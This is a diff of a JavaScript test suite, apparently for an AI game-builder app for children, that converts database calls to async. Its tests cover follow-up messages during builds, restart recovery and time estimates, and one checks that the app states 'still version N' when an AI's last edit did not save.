+  await runTurn({ user: u, gameId: g.id, text: 'a fox game', emit: async n => { if (n === 'text' && !sent) sent = await runner.submit({ user: await auth.getUser(u.id), game: await games.getGame(g.id), text: 'a castle with a dragon', t: tEn }); } }); // db-async: awaited (an event)
   const res = await sent;
-  await until(() => !runner.isBusy(g.id));
+  await until(async () => !(await runner.isBusy(g.id)));
   assert.ok(res.body.refused || res.status === 202, JSON.stringify(res.body));
   assert.doesNotMatch(JSON.stringify(streamed().slice(before).map(x => x.body.messages)), /castle/);
   script.length = 0;
 });
 
 test('CL-8 the request stays as it was: same keys, the follow-ups section in the system prompt, and messages only ever appended', async () => {
-  const u = fuUser('FuKid8'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid8'); const g = await games.createGame(u.id, {});
   assert.match(SYSTEM_PROMPT, /# New messages while you work/);
   const { calls } = await fuTurn(u, g, 'a fox game', [[WRITE], [EDIT], [{ type: 'text', text: 'Done!' }]], (n, d) => n === 'step' && d.key === 'write');
   const keys = calls.map(c => Object.keys(c.body).sort().join());
@@ -689,7 +690,7 @@ test('CL-8 the request stays as it was: same keys, the follow-ups section in the
 });
 
 test('CL-9 the next build\'s history has the follow-up where it was sent, with user and assistant in turns', async () => {
-  const u = fuUser('FuKid9'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid9'); const g = await games.createGame(u.id, {});
   await fuTurn(u, g, 'a fox game', [[{ type: 'text', text: 'Building! ' }, WRITE], [{ type: 'text', text: 'Dragon done!' }]], (n, d) => n === 'version' && d.number === 1);
   script.push([{ type: 'text', text: 'You are welcome!' }]);
   await runTurn({ user: u, gameId: g.id, text: 'thanks', emit: () => {} });
@@ -704,28 +705,28 @@ test('CL-9 the next build\'s history has the follow-up where it was sent, with u
 });
 
 test('CL-14 "read" only when the model answered: a failed round drops it (put back); a restart hands it to the resumed attempt', async () => {
-  const u = fuUser('FuKid14'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid14'); const g = await games.createGame(u.id, {});
   const { events } = await fuTurn(u, g, 'a fox game', [[WRITE], 'error400'], (n, d) => n === 'step' && d.key === 'write');
   const st = events.filter(e => e[0] === 'inbox').map(e => e[1].status);
   assert.deepEqual(st, ['waiting', 'reading', 'dropped']);
-  assert.deepEqual([fuOf(g.id)[0].status, fuOf(g.id)[0].why], ['dropped', 'error']);
+  assert.deepEqual([(await fuOf(g.id))[0].status, (await fuOf(g.id))[0].why], ['dropped', 'error']);
   script.push([{ type: 'text', text: 'Okay!' }]);
   await runTurn({ user: u, gameId: g.id, text: 'thanks', emit: () => {} });
   assert.doesNotMatch(JSON.stringify(streamed().at(-1).body.messages), /make it a dragon/);
 
   // A restart while the round that carries it is still streaming: the resumed attempt reads it in its round 1.
-  const g2 = games.createGame(u.id, {});
+  const g2 = await games.createGame(u.id, {});
   script.push([WRITE], { hold: 3000, blocks: [{ type: 'text', text: 'Ooh, a dragon!' }] }, [{ type: 'text', text: 'Carrying on with the dragon!' }]);
   let added = false;
-  const r = await runTurn({ user: u, gameId: g2.id, text: 'a fox game', emit: (n, d) => {
-    if (n === 'step' && d.key === 'write' && !added) { added = true; runner._acceptScreened(g2.id, auth.getUser(u.id), 'make it a dragon'); }
-    if (n === 'inbox' && d.status === 'reading') setTimeout(() => runner.handOff(), 100);
+  const r = await runTurn({ user: u, gameId: g2.id, text: 'a fox game', emit: async (n, d) => { // db-async: awaited (an event: the runner drops what it returns)
+    if (n === 'step' && d.key === 'write' && !added) { added = true; await runner._acceptScreened(g2.id, await auth.getUser(u.id), 'make it a dragon'); }
+    if (n === 'inbox' && d.status === 'reading') setTimeout(async () => await runner.handOff(), 100);
   } });
   assert.equal(r.error, 'restart');
-  assert.equal(fuOf(g2.id)[0].status, 'reading', 'handed over but never answered');
+  assert.equal((await fuOf(g2.id))[0].status, 'reading', 'handed over but never answered');
   const ev = [];
-  runner.attach(g2.id, { userId: u.id, locale: 'en', compat: false, send: (n, d) => ev.push([n, d]), close() {} });
-  assert.equal(runner.recover().resumed, 1);
+  await runner.attach(g2.id, { userId: u.id, locale: 'en', compat: false, send: (n, d) => ev.push([n, d]), close() {} });
+  assert.equal((await runner.recover()).resumed, 1);
   const job = runner.jobFor(g2.id);
   await runner.idle(job);
   const first = streamed().at(-1).body.messages.at(-1);
@@ -733,13 +734,13 @@ test('CL-14 "read" only when the model answered: a failed round drops it (put ba
   const reading = idx(ev, 'inbox', d => d.status === 'reading'), read = idx(ev, 'inbox', d => d.status === 'read');
   assert.ok(reading >= 0 && read > reading); assert.equal(ev[reading][1].n, 1);
   assert.ok(read > idx(ev, 'text', d => /Carrying on/.test(d.text)), 'read only after the answer streamed');
-  assert.deepEqual([fuOf(g2.id)[0].status, fuOf(g2.id)[0].readTurn], ['read', job.id]);
+  assert.deepEqual([(await fuOf(g2.id))[0].status, (await fuOf(g2.id))[0].readTurn], ['read', job.id]);
   assert.equal(script.length, 0);
 });
 
 test('CL-13 estimates for the AI: a Pro build is in the Pro bucket with its rounds and tokens; an error still had its estimate', async () => {
-  const u = auth.createUser({ username: 'EtaKid1', password: 'secret1' }); const g = games.createGame(u.id, {});
-  const row = () => q.get('SELECT * FROM builder_turns WHERE game_id=? ORDER BY created_at DESC, rowid DESC LIMIT 1', g.id);
+  const u = await auth.createUser({ username: 'EtaKid1', password: 'secret1' }); const g = await games.createGame(u.id, {});
+  const row = async () => await qa.get('SELECT * FROM builder_turns WHERE game_id=? ORDER BY created_at DESC, rowid DESC LIMIT 1', g.id);
   script.push(
     [{ type: 'tool_use', name: 'write_game', input: { html: GAME, notes: 'First version' } }],
     [{ type: 'tool_use', name: 'test_notes', input: { checklist: ['Hop'] } }, { type: 'tool_use', name: 'ask_user', input: { question: 'What next?', options: ['Make it harder'] } }],
@@ -748,7 +749,7 @@ test('CL-13 estimates for the AI: a Pro build is in the Pro bucket with its roun
   await runTurn({ user: u, gameId: g.id, text: 'a fox jumping game', pro: true, emit: (n, d) => events.push([n, d]) });
   const start = events.find(e => e[0] === 'eta')[1], done = events.find(e => e[0] === 'done')[1];
   assert.deepEqual([start.phase, start.p, start.src, start.show, start.lo, start.hi], ['start', 'ai', 'default', 'range', 2, 6], 'Pro: about 2–6 minutes, a first guess (a teacher\'s build: audit 5 timed 199 s and 353 s)');
-  let r = row();
+  let r = await row();
   assert.deepEqual(['est_key', 'kind', 'end_reason', 'versions'].map(k => r[k]), ['ai:pro:new:2d', 'new', 'ok', 1]);
   assert.equal(r.model_calls, done.steps.r); assert.equal(r.model_calls, 2);
   assert.equal(r.tokens_out, done.steps.to); assert.equal(r.tokens_out, 2 * 42, 'what the fake API said it wrote');
@@ -757,7 +758,7 @@ test('CL-13 estimates for the AI: a Pro build is in the Pro bucket with its roun
   // An error: charged, so it had its estimate; never a sample.
   const err = await stepTurn(u, g, 'make it harder', ['error400']);
   assert.equal(err.events.filter(e => e[0] === 'eta').length, 1);
-  r = row();
+  r = await row();
   assert.deepEqual(['end_reason', 'sample', 'est_key'].map(k => r[k]), ['error', 0, 'ai:std:change:2d']);
 });
 
@@ -765,7 +766,7 @@ test('CL-13 estimates for the AI: a Pro build is in the Pro bucket with its roun
 // save (its edit's text was not in the game) and it ends saying it is done anyway: the builder hears, in the app's own
 // words, that the game is still the version that saved. A last change that saved says nothing more.
 test('the last change did not save: the reply ends with the app\'s own "still version N", whatever the AI said', async () => {
-  const u = auth.createUser({ username: 'VerifyKid', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'VerifyKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
   script.push(
     [{ type: 'tool_use', name: 'write_game', input: { notes: 'First version', html: GAME } }],
     [{ type: 'tool_use', name: 'edit_game', input: { notes: 'Faster fox', edits: [{ find: 'speed: 9', replace: 'speed: 3' }] } }],
@@ -776,9 +777,9 @@ test('the last change did not save: the reply ends with the app\'s own "still ve
   const said = events.filter(e => e[0] === 'text').map(e => e[1].text).join('');
   assert.match(said, /Done! The fox is faster now\./);
   assert.ok(said.endsWith(tEn('builder.lastNotSaved', { n: 1 })), said.slice(-200));
-  assert.match(games.getVersion(games.getGame(g.id).current_version_id).html, /speed: 1/, 'the game really is still version 1');
+  assert.match((await games.getVersion((await games.getGame(g.id)).current_version_id)).html, /speed: 1/, 'the game really is still version 1');
   // A last change that saved: no such line.
-  const g2 = games.createGame(u.id, {});
+  const g2 = await games.createGame(u.id, {});
   script.push([{ type: 'tool_use', name: 'write_game', input: { notes: 'First version', html: GAME } }], [{ type: 'text', text: 'Done!' }]);
   const ev2 = [];
   await runTurn({ user: u, gameId: g2.id, text: 'a fox game', emit: (n, d) => ev2.push([n, d]) });
